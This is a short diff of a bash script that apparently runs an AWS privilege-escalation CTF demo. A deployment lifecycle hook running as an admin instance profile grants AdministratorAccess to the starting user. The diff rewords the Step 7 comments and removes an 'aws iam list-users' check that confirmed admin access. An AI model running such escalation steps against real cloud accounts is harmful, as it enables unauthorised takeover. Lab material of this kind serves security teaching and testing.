@@ -295,8 +295,8 @@ fi
 echo -e "${GREEN}✓ Deployment succeeded — lifecycle hook executed as instance profile (AdministratorAccess)${NC}"
 echo -e "${GREEN}✓ Hook attached AdministratorAccess to starting user${NC}\n"
 
-# [EXPLOIT] Step 7: Verify admin access with escalated starting user credentials
-echo -e "${YELLOW}Step 7: Verifying administrator access with escalated starting user${NC}"
+# [EXPLOIT] Step 7: Escalation is proven by the CTF flag capture step
+echo -e "${YELLOW}Step 7: Escalation will be proven by the CTF flag capture step${NC}"
 use_starting_creds
 export AWS_REGION=$AWS_REGION
 
@@ -304,17 +304,6 @@ export AWS_REGION=$AWS_REGION
 echo -e "${YELLOW}Waiting 15 seconds for IAM policy attachment to propagate...${NC}"
 sleep 15
 echo -e "${GREEN}✓ IAM propagation wait complete${NC}\n"
-
-echo "Attempting to list IAM users (requires admin access)..."
-show_cmd "Attacker (now admin)" "aws iam list-users --max-items 3 --output table"
-if aws iam list-users --max-items 3 --output table; then
-    echo -e "${GREEN}✓ Successfully listed IAM users!${NC}"
-    echo -e "${GREEN}✓ ADMIN ACCESS CONFIRMED${NC}"
-else
-    echo -e "${RED}✗ Failed to list users${NC}"
-    exit 1
-fi
-echo ""
 
 # Escalation succeeded — mark demo as completed now so the exit trap does not
 # attempt to stop an already-finished deployment if flag capture fails below.
